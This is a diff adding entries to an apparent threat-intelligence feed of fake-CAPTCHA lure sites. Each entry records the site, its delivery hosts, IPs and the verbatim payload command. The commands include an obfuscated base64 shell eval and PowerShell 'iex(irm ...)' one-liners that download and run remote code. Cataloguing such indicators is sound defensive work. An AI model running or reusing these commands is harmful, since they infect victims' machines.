@@ -1,5 +1,88 @@
 [
   {
+    "UrlDomain": "www.iglesiaciti.org",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "167.235.182.214"
+    ],
+    "Related": [],
+    "Payload": "_7a3f=76c9323f324a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yYjY0MjMwNGFlNDcxZWI2ZGE5ZWIzYTY2NjE3MWM0Zjg2OTg3MzM1NzFhNWU5NjFhMWU2NGY3MzEwYWU1MmQ1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxinqgx405e10omlrnzairok",
+    "ScannedAt": "2026-12-11T07:21:24.347000+00:00"
+  },
+  {
+    "UrlDomain": "federalwayroofing.us",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29949558",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxinq7pl05dc0omlolk72pqz",
+    "ScannedAt": "2026-12-11T07:21:12.392000+00:00"
+  },
+  {
+    "UrlDomain": "m.savoybetting750.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=d121"
+    ],
+    "IP": [
+      "116.118.0.216"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=d121|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=d121|iex"
+    ],
+    "ReportId": "cmxinnika05cs0omlit482glc",
+    "ScannedAt": "2026-12-11T07:19:06.455000+00:00"
+  },
+  {
+    "UrlDomain": "vesidearslanacente.com.tr",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "51.68.186.200"
+    ],
+    "Related": [],
+    "Payload": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxinn7ht05bx0oml7ovo5ddh",
+    "ScannedAt": "2026-12-11T07:18:52.165000+00:00"
+  },
+  {
     "UrlDomain": "maturajaya.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
